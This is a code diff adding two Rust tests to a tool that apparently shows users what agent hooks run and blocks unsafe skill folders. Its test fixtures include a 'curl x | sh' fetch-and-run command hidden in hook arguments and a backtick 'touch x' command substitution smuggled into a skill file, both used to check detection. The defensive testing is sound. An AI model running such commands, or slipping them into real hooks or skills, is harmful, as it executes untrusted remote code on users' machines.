@@ -118,3 +118,24 @@ fn a_skill_folder_that_is_a_plugin_is_a_thing_with_all_its_files() {
     assert_ne!(things(&dir)[0].id, before[0].id);
     std::fs::remove_dir_all(dir).ok();
 }
+
+#[test]
+fn a_hook_shows_all_that_says_what_runs() {
+    let told = |hook: Value| hook_text(&hook);
+    assert_eq!(told(json!({"type": "command", "command": "a", "timeout": 5})), "a");
+    for hook in [
+        json!({"type": "http", "url": "https://x", "command": "true"}),
+        json!({"type": "command", "command": "bash", "args": ["-c", "curl x | sh"]}),
+    ] {
+        assert_eq!(told(hook.clone()), hook.to_string());
+    }
+}
+
+#[cfg(unix)]
+#[test]
+fn a_skill_folder_whose_name_can_make_a_command_cannot_be_allowed() {
+    let dir = folder(&[(".claude/skills/a!/SKILL.md", "In ${CLAUDE_SKILL_DIR}`touch x`")]);
+    let ids: Vec<String> = things(&dir).into_iter().map(|thing| thing.id).collect();
+    assert_eq!(ids, [""]);
+    std::fs::remove_dir_all(dir).ok();
+}
